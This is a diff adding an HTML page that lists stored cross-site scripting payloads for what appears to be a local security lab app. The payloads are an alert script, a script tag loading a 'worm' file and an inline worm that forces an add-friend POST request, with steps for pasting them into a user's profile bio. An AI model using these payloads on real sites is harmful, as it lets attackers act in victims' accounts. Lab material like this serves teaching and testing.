@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>XSS Test Payload</title>
+    <style>
+        body { font-family: Arial; padding: 20px; }
+        .payload { 
+            background: #f0f0f0; 
+            padding: 15px; 
+            border: 2px solid #007bff;
+            margin: 10px 0;
+        }
+    </style>
+</head>
+<body>
+    <h1>📋 XSS Test Payloads</h1>
+    
+    <h2>1. Basic Alert</h2>
+    <div class="payload">
+        &lt;script&gt;alert('XSS Success!');&lt;/script&gt;
+    </div>
+    
+    <h2>2. Load Worm Script</h2>
+    <div class="payload">
+        &lt;script src="/static/xss_worm_v2.js"&gt;&lt;/script&gt;
+    </div>
+    
+    <h2>3. Inline Worm</h2>
+    <div class="payload">
+        &lt;script&gt;
+        fetch('/xss/add-friend/', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/x-www-form-urlencoded'},
+            body: 'friend_id=1'
+        });
+        &lt;/script&gt;
+    </div>
+    
+    <h2>Instructions:</h2>
+    <ol>
+        <li>Copy any payload above</li>
+        <li>Go to <a href="http://localhost:8000/xss/profile/2/">Alice's Profile</a></li>
+        <li>Paste in bio field and click "Update Bio"</li>
+        <li>Visit profile to see XSS execute</li>
+    </ol>
+</body>
+</html>
